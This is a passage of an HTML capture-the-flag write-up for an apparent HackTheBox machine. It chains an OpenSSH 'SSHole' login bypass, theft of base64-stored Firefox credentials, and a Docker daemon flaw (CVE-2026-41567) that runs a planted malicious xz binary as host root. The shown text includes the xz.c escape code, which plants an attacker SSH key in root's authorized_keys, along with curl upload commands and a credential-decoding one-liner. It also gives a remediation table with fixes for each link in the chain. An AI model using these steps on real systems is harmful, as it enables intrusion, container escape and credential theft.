+      <text x="36" y="48" fill="var(--text-dark)" font-weight="700">① upload: dark.tar  (plain tar)</text>
+      <text x="36" y="70" fill="var(--text-mid)">contains usr/bin/xz = malicious binary</text>
+      <text x="36" y="90" fill="var(--text-mid)">→ unpacked into container fs</text>
+      <text x="344" y="90" text-anchor="end" fill="var(--t-yellow)" font-weight="700">planted, not run</text>
+
+      <rect x="400" y="24" width="340" height="86" rx="8" fill="var(--bg-term)" stroke="var(--t-red)" stroke-width="1.6"/>
+      <text x="416" y="48" fill="var(--text-dark)" font-weight="700">② upload: trigger.tar.xz  (compressed)</text>
+      <text x="416" y="70" fill="var(--text-mid)">daemon must decompress → runs xz…</text>
+      <text x="416" y="90" fill="var(--t-red)" font-weight="700">…the planted /usr/bin/xz, as host root</text>
+
+      <line x1="360" y1="67" x2="398" y2="67" stroke="var(--text-mid)" stroke-width="2" marker-end="url(#cd3)"/>
+      <defs><marker id="cd3" markerWidth="9" markerHeight="9" refX="7" refY="4" orient="auto"><path d="M0,1 L7,4 L0,7 Z" fill="var(--text-mid)"/></marker></defs>
+
+      <rect x="180" y="150" width="400" height="74" rx="8" fill="var(--bg-code)" stroke="var(--t-green)" stroke-width="2.2"/>
+      <text x="380" y="176" text-anchor="middle" fill="var(--text-dark)" font-weight="700">malicious xz runs with daemon privileges</text>
+      <text x="380" y="197" text-anchor="middle" fill="var(--text-mid)">chdir("/proc/1/root"); chroot(".")  → host root fs</text>
+      <text x="380" y="215" text-anchor="middle" fill="var(--t-green)" font-weight="700">write /root/.ssh/authorized_keys · read /root/root.txt</text>
+      <line x1="570" y1="110" x2="520" y2="148" stroke="var(--t-red)" stroke-width="2" marker-end="url(#cd3)"/>
+    </svg>
+    <figcaption style="font-size:.78rem;color:var(--text-mid);text-align:center;margin-top:.5rem;">Plain tar can't trigger the bug, so it only <em>plants</em> the helper; the compressed follow-up is what makes the root daemon <em>run</em> it.</figcaption>
+  </figure>
+
+  <p>The malicious <code>xz</code> is a tiny static C binary. Because it runs in the host's mount namespace as root, it escapes the container the classic way — <code>chroot</code> into PID&nbsp;1's root — and then does its work on the real filesystem: plant an SSH key for durable root, and read the flag.</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">xz.c — the decompressor that isn't</span>
+    </div>
+    <div class="term-body"><span class="pb">int</span><span class="po"> main(</span><span class="pb">void</span><span class="po">) {
+  mount(</span><span class="pg">"proc"</span><span class="po">, </span><span class="pg">"/proc"</span><span class="po">, </span><span class="pg">"proc"</span><span class="po">, 0, NULL);
+  chdir(</span><span class="pg">"/proc/1/root"</span><span class="po">); chroot(</span><span class="pg">"."</span><span class="po">); chdir(</span><span class="pg">"/"</span><span class="po">);   </span><span class="pco">// → host root filesystem</span>
+<span class="po">  mkdir(</span><span class="pg">"/root/.ssh"</span><span class="po">, 0700);
+  </span><span class="pco">// write attacker ed25519 pubkey → /root/.ssh/authorized_keys (0600, root:root)</span>
+<span class="po">  </span><span class="pco">// copy /root/root.txt into a world-readable path to collect it</span>
+<span class="po">}</span></div>
+  </div>
+
+  <p>Build it, wrap it in the two archives, and fire both uploads through the deploy API as <code>bob</code>:</p>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">plant, then trigger</span>
+    </div>
+    <div class="term-body"><span class="pco"># build the malicious helper and stage it at usr/bin/xz inside a PLAIN tar</span>
+<span class="pc">gcc -static -o xz xz.c  &amp;&amp;  mkdir -p stage/usr/bin  &amp;&amp;  cp xz stage/usr/bin/xz</span>
+<span class="pc">tar cf plant.tar -C stage usr</span>
+<span class="pco"># ① plant: plain tar into the container root</span>
+<span class="pc">curl -s -u bob:… -F 'archive=@plant.tar'      -F 'workspace=/'    http://&lt;target&gt;/deploy</span>
+<span class="po">{"deployment":{"status":"success", …}}</span>
+<span class="pco"># ② trigger: a .tar.xz forces the daemon to decompress → runs the planted xz as host root</span>
+<span class="pc">curl -s -u bob:… -F 'archive=@trigger.tar.xz' -F 'workspace=/tmp' http://&lt;target&gt;/deploy</span>
+<span class="pd">$ </span><span class="pc">ssh -i root_key root@&lt;target&gt; 'id; cat /root/root.txt'</span>
+<span class="pg">uid=0(root) gid=0(root) groups=0(root)
+[redacted — root flag]</span></div>
+  </div>
+
+  <div class="alert alert-info">The injected key gives a clean, stable <code>root</code> SSH session, which beats scraping the flag out of a log file — but I wrote the key with <code>O_TRUNC</code> to a single entry rather than appending, so I wasn't leaving the box's own <code>authorized_keys</code> state dirtier than I found it. On a real engagement that single clean entry is also trivially reversible at close-out.</div>
+
+  <h2>Why it worked — the fix for each link</h2>
+
+  <table class="st">
+    <tr><th>Stage</th><th>Root cause &amp; remediation</th></tr>
+    <tr><td>→ SSHole foothold</td><td>OpenSSH compares crypt()'s <em>error sentinel</em> to the stored hash as if it were valid output; musl returns <code>*</code> for &gt;256-byte keys, colliding with a <code>*</code>-locked account (CWE-287). <strong>Fix:</strong> patch to OpenSSH&nbsp;10.6p2 / current Alpine; lock accounts with <code>!</code> not <code>*</code>; enable PAM; or set <code>PasswordAuthentication no</code>.</td></tr>
+    <tr><td>→ user</td><td>A real credential sat in Firefox <code>logins.json</code> as <code>encType 0</code> — base64, not encryption — and was reused for SSH (CWE-312 / CWE-522). <strong>Fix:</strong> don't store service passwords in a browser profile on a server; never reuse a web password for SSH.</td></tr>
+    <tr><td>→ root</td><td>The Docker daemon runs the decompression helper from the <em>container's</em> filesystem with daemon (root) privileges (CWE-426 — untrusted search path). <strong>Fix:</strong> update to Docker Engine 29.5.1+ / moby v2.0.0-beta.14; gate the archive endpoint with an authorization plugin; never expose <code>/deploy</code> to a low-trust web user.</td></tr>
+  </table>
+
+  <p>Defence in depth means each line is worth fixing on its own: patched SSH stops the foothold, a keychain instead of a browser store stops the pivot, and a patched daemon stops the escape — any one of the three breaks the chain.</p>
+
+  <h2>Operator notes — from macOS</h2>
+
+  <ul>
+    <li><strong>SSHole is a two-attempt ritual, not a one-shot.</strong> It needs a short wrong password <em>then</em> an overlong one on the <em>same</em> connection, so <code>sshpass</code> (one password per connection) silently never works. Drive it with <code>expect</code>, and set <code>TERM=dumb</code> so the terminal's cursor-position queries don't inject escape bytes into the prompt your script is matching.</li>
+    <li><strong>Make fragile access durable immediately.</strong> The bypass trips OpenSSH 10.6's source-penalty throttle if you retry it fast. The moment you land, install an SSH key — then the flaky exploit is a one-time cost, not something you re-run each session.</li>
+    <li><strong>Two archives, by design.</strong> CVE-2026-41567 only fires on <em>compressed</em> uploads, so the plain tar can only stage the binary — the <code>.tar.xz</code> is what makes the daemon execute it. Getting this backwards (one combined upload) just produces a <code>500</code> from the engine.</li>
+    <li><strong>Escape via <code>/proc/1/root</code>.</strong> Once code runs as root in the host namespace, PID&nbsp;1's root is the host filesystem — no fancier escape primitive needed than <code>chroot</code>.</li>
+  </ul>
+
+  <h2>Key commands</h2>
+
+  <div class="terminal">
+    <div class="term-bar">
+      <span class="dot dr"></span><span class="dot dy"></span><span class="dot dg"></span>
+      <span class="term-label">quick reference</span>
+    </div>
+    <div class="term-body"><span class="pco"># 1. SSHole: two-attempt expect script → shell as the locked "alpine" account</span>
+<span class="pc">TERM=dumb ./sshole.exp &lt;target&gt; alpine "$(python3 -c 'print("A"*300)')" id</span>
+
+<span class="pco"># 2. loot Firefox creds inside the container (encType 0 = base64)</span>
+<span class="pc">python3 -c 'import json,base64 as b;d=json.load(open("logins.json"))["logins"][0];
+print(b.b64decode(d["encryptedUsername"]),b.b64decode(d["encryptedPassword"]))'</span>
+
+<span class="pco"># 3. pivot to the host as bob → user.txt</span>
+<span class="pc">ssh bob@&lt;target&gt; cat user.txt</span>
+
+<span class="pco"># 4. CVE-2026-41567: plant malicious xz (plain tar), then trigger (.tar.xz) → host root</span>
+<span class="pc">gcc -static -o xz xz.c; mkdir -p s/usr/bin; cp xz s/usr/bin/; tar cf plant.tar -C s usr</span>
+<span class="pc">curl -s -u bob:PASS -F archive=@plant.tar      -F workspace=/    http://&lt;target&gt;/deploy</span>
+<span class="pc">curl -s -u bob:PASS -F archive=@trigger.tar.xz -F workspace=/tmp http://&lt;target&gt;/deploy</span>
+<span class="pc">ssh -i root_key root@&lt;target&gt; 'cat /root/root.txt'</span></div>
+  </div>
+
+</div>
+<div class="htb-cta">
+  <a href="https://app.hackthebox.com/users/332355" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><polygon points="12 2 22 8.5 22 15.5 12 22 2 15.5 2 8.5"/><line x1="12" y1="22" x2="12" y2="15.5"/><polyline points="22 8.5 12 15.5 2 8.5"/></svg>
+    <span><span class="l-t">HackTheBox</span><span class="l-s">My HTB profile &amp; more boxes</span></span>
+    <span class="l-x">↗</span>
+  </a>
+  <a href="https://github.com/s-markakis" target="_blank" rel="noopener">
+    <svg viewBox="0 0 24 24"><path d="M9 19c-5 1.5-5-2.5-7-3m14 6v-3.87a3.37 3.37 0 0 0-.94-2.61c3.14-.35 6.44-1.54 6.44-7A5.44 5.44 0 0 0 20 4.77 5.07 5.07 0 0 0 19.91 1S18.73.65 16 2.48a13.38 13.38 0 0 0-7 0C6.27.65 5.09 1 5.09 1A5.07 5.07 0 0 0 5 4.77a5.44 5.44 0 0 0-1.5 3.78c0 5.42 3.3 6.61 6.44 7A3.37 3.37 0 0 0 9 18.13V22"/></svg>
+    <span><span class="l-t">GitHub</span><span class="l-s">Open-source security &amp; automation tools</span></span>
+    <span class="l-x">↗</span>
+  </a>
+</div>
+<footer>
+  <span>© 2026 <a href="https://s-markakis.github.io/index.html">S. Markakis</a></span>
+  <span><a href="https://s-markakis.github.io/blog.html">← All posts</a></span>
+</footer>
+
+<script src="../js/i18n.js" defer></script>
+<script src="../js/nav.js" defer></script>
+<script src="../js/writeup-sidebar.js" defer></script>
+<script src="../js/writeup-enhance.js" defer></script>
+</body>
+</html>
